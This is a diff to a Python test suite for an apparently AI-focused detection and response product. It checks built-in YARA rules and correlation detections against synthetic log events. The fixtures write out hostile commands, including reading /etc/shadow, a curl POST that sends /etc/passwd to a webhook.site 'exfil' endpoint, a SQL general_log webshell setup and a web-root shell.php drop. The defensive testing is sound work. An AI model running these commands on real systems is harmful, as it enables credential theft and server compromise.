@@ -202,6 +202,9 @@ def _restore_settings(original):
         "auto_response": original.get("auto_response", "propose"),
         "custom_actions": original.get("custom_actions", ["block_ip", "quarantine_file"]),
         "custom_min_severity": original.get("custom_min_severity", "high"),
+        "yara_scan_interval_seconds": original.get("yara_scan_interval_seconds", 43200),
+        "collect_interval_seconds": original.get("collect_interval_seconds", 60),
+        "retention_days": original.get("retention_days", 30),
     })
 
 
@@ -316,3 +319,96 @@ def test_enforcement_modes_policy_and_high_alert_execution(monkeypatch):
             db.commit()
         finally:
             db.close()
+
+
+def test_artex_detection_pack_rules_and_correlation():
+    """ARTEX agentic-framework detection pack: YARA rules + behavioral rules."""
+    db = SessionLocal()
+    try:
+        added = service.seed_builtin_yara(db)
+        assert added >= 0
+        rules = {r.name: r for r in db.query(YaraRule).filter(YaraRule.builtin == 1).all()}
+        expected = {"AIDR_ARTEX_Agent_Strings", "AIDR_JSP_Webshell", "AIDR_ASPX_Webshell",
+                    "AIDR_SQL_Log_Webshell", "AIDR_Secret_Harvester", "AIDR_WebRoot_Script_Drop"}
+        assert expected <= set(rules)
+        # All built-in rules validate and the ARTEX rule matches a known marker.
+        for r in rules.values():
+            ok, _names, errors = yara_engine.validate_source(r.source)
+            assert ok, f"{r.name}: {errors}"
+        res = service.test_yara_rule(rules["AIDR_ARTEX_Agent_Strings"].source,
+                                     "GET / HTTP/1.1\nUser-Agent: artex-enrich/1.0\nartex-probe-12345.jsp")
+        assert res["ok"] and any(m["rule"] == "AIDR_ARTEX_Agent_Strings" for m in res["matches"])
+        # Re-seeding restores a missing built-in on an existing tenant.
+        victim = db.query(YaraRule).filter(YaraRule.name == "AIDR_ARTEX_Agent_Strings").first()
+        db.delete(victim)
+        db.commit()
+        assert service.seed_builtin_yara(db) == 1
+    finally:
+        db.close()
+
+    now = time.time()
+
+    def ingest(events):
+        r = client.post("/api/aidr/events/ingest", headers=OPERATOR, json={"events": events})
+        assert r.status_code == 201, r.text
+        return r.json()
+
+    def inc_titles():
+        items = client.get("/api/incidents", headers=VIEWER).json()
+        return [i for i in items if i.get("source") == "aidr"]
+
+    # ARTEX default user agent + probe file marker
+    ingest([{"ts": now, "source": "web", "category": "http", "action": "http_request",
+             "src_ip": "203.0.113.10",
+             "message": "GET /admin HTTP/1.1 User-Agent: artex-enrich/1.0"}])
+    ingest([{"ts": now + 0.1, "source": "linux-journal", "category": "file",
+             "file_path": "/var/www/html/artex-probe-12345.jsp",
+             "message": "file created artex-probe-12345.jsp"}])
+    # Password spraying across accounts
+    ingest([{"ts": now + 1 + i * 0.2, "source": "linux-journal",
+             "message": f"Failed password for user{i} from 203.0.113.20"} for i in range(6)])
+    # Machine-speed web probing burst
+    ingest([{"ts": now + 2 + i * 0.05, "source": "web", "category": "http",
+             "action": "http_request", "src_ip": "203.0.113.30",
+             "message": f"GET /path-{i} HTTP/1.1"} for i in range(16)])
+    # Secret-file access burst
+    ingest([{"ts": now + 3 + i * 0.2, "source": "linux-journal",
+             "message": "cat /etc/shadow", "process": f"cat /etc/shadow {i}"} for i in range(3)])
+    # Web server spawning shell, SQL general_log webshell, webhook egress, web-root drop
+    ingest([{"ts": now + 4, "source": "linux-journal",
+             "message": "httpd spawned /bin/sh -c id"}])
+    ingest([{"ts": now + 4.2, "source": "windows-system", "category": "process",
+             "message": "SET GLOBAL general_log_file='/var/www/html/shell.jsp'"}])
+    ingest([{"ts": now + 4.4, "source": "linux-journal",
+             "message": "curl -X POST https://abc123.webhook.site/exfil -d @/etc/passwd"}])
+    ingest([{"ts": now + 4.6, "source": "linux-journal",
+             "message": "python3 wrote /var/www/html/upload/shell.php"}])
+
+    titles = " | ".join(i["title"] for i in inc_titles())
+    assert "ARTEX default user agent" in titles
+    assert "ARTEX probe file marker" in titles
+    assert "Password spraying" in titles
+    assert "Machine-speed web probing" in titles
+    assert "Secret-file access burst" in titles
+    assert "Web server process spawned" in titles
+    assert "SQL general_log" in titles
+    assert "webhook / OAST" in titles
+    assert "Script file dropped in web root" in titles
+    cats = {i["category"] for i in inc_titles()}
+    assert {"artex", "auth", "web", "credential_access"} <= cats
+
+    # Catalog exposes the new behavioral detections.
+    catalog = {d["id"] for d in client.get("/api/aidr/detections", headers=VIEWER).json()["correlation"]}
+    assert {"COR-SPRAY", "COR-WEB-BURST", "COR-ARTEX-MARKERS", "COR-WEBSHELL",
+            "COR-WEBHOOK-OAST", "COR-SECRET-BURST"} <= catalog
+
+    # YARA scan schedule is configurable.
+    original = client.get("/api/aidr/settings", headers=ADMIN).json()
+    try:
+        patched = client.patch("/api/aidr/settings", headers=ADMIN,
+                               json={"yara_scan_interval_seconds": 3600})
+        assert patched.status_code == 200 and patched.json()["yara_scan_interval_seconds"] == 3600
+        assert client.patch("/api/aidr/settings", headers=ADMIN,
+                            json={"yara_scan_interval_seconds": 5}).status_code == 422
+    finally:
+        _restore_settings(original)
